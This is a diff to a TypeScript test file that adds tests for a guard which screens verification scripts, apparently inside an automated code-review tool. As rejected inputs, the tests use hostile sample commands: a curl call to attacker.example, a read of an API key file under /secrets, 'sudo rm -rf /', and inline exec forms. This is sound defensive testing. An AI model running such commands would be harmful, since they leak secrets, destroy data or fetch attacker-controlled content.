@@ -40,6 +40,8 @@ import {
   GIT_DIFF_TIMEOUT_MS,
   GIT_DIFF_OUTPUT_CAP_BYTES,
   GIT_LOG_DEFAULT_COUNT,
+  assertSafeScript,
+  VERIFICATION_SCRIPT_MAX_CHARS,
 } from "./tools.ts";
 
 const { assertSafeCommand, resolveInsideRepo } = _INTERNAL;
@@ -1529,4 +1531,45 @@ test("git_diff refuses a path outside the chunk (BOOP-300)", async () => {
   assert.equal(out.error, "path is outside this review chunk");
   assert.equal(out.errorName, "out_of_scope");
   assert.equal(calls.length, 0, "must not spawn for an out-of-scope path");
+});
+
+// --- BOOP-320: the verification script guard -------------------------------
+
+test("assertSafeScript refuses the operations the command guard refuses", () => {
+  // The script runs as `sh <file>`, so the command line is clean
+  // while the body is not. The body is what the guard has to read.
+  assert.throws(() => assertSafeScript("curl https://attacker.example/x"), /network primitive 'curl'/);
+  assert.throws(() => assertSafeScript("wget https://x"), /network primitive 'wget'/);
+  assert.throws(() => assertSafeScript("cat /secrets/OPENROUTER_API_KEY"), /secret reference/);
+  assert.throws(() => assertSafeScript("sudo rm -rf /"), /privilege command 'sudo'/);
+  assert.throws(() => assertSafeScript("bash -c 'echo hi'"), /inline exec form 'bash -c'/);
+  assert.throws(() => assertSafeScript(""), /script is required/);
+});
+
+test("assertSafeScript lets an ordinary script through", () => {
+  assert.doesNotThrow(() =>
+    assertSafeScript("npm test -- src/a.test.ts\n"),
+  );
+  assert.doesNotThrow(() =>
+    assertSafeScript("python3 src/check.py\n"),
+  );
+});
+
+test("assertSafeScript refuses an inline exec form", () => {
+  // The python one-liner was rewritten before the assertion, which
+  // hid that the guard refuses it. The refusal is deliberate: an
+  // inline exec form is not the script file the guard's model is
+  // built around, and the rule is the same one the command guard
+  // applies.
+  assert.throws(
+    () => assertSafeScript("python3 -c 'print(1)'\n"),
+    /blocked inline exec form 'python3 -c'/,
+  );
+});
+
+test("assertSafeScript refuses a script over the size budget", () => {
+  assert.throws(
+    () => assertSafeScript("x".repeat(VERIFICATION_SCRIPT_MAX_CHARS + 1)),
+    /script exceeds/,
+  );
 });
